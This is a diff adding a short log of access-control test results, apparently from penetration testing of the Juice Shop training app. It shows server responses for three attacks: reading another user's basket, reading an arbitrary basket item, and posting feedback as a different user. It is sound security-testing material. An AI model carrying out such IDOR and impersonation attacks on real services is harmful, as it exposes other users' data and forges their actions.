@@ -1,0 +1,8 @@
+=== I1: IDOR - read another user's basket (we are user id 1 / bid 1) ===
+{"status":"success","data":{"id":2,"coupon":null,"UserId":2,"createdAt":"2026-10-16T16:01:11.398Z","updatedAt":"2026-10-16T16:01:11.398Z","Products":[{"id":4,"name":"Raspberry Juice (1000ml)","description":"Made from blended Raspberry Pi, water and sugar.","price":4.99,"deluxePrice":4.99,"image":"raspberry_juice.jpg","alternateImages":[{"file":"raspberry_juice-1x.avif","format":"image/avif","density":"1x"},{"file":"raspberry_juice-2x.avif","format":"image/avif","density":"2x"},{"file":"raspberry_juice-3x.avif","format":"image/avif","density":"3x"}],"createdAt":"2026-10-16T16:01:11.252Z","updatedAt":"2026-10-16T16:01:11.252Z","deletedAt":null,"BasketItem":{"ProductId":4,"BasketId":2,"id":4,"q
+
+=== I2: IDOR - read arbitrary basket item by ID ===
+{"status":"success","data":{"ProductId":1,"BasketId":1,"id":1,"quantity":2,"createdAt":"2026-10-16T16:01:11.434Z","updatedAt":"2026-10-16T16:01:11.434Z"}}
+
+=== I3: Broken access control - POST feedback as another user (UserId=2) ===
+{"status":"success","data":{"id":23,"comment":"Forged feedback attribution demo","rating":5,"UserId":2,"updatedAt":"2026-10-16T16:18:35.808Z","createdAt":"2026-10-16T16:18:35.808Z"}}
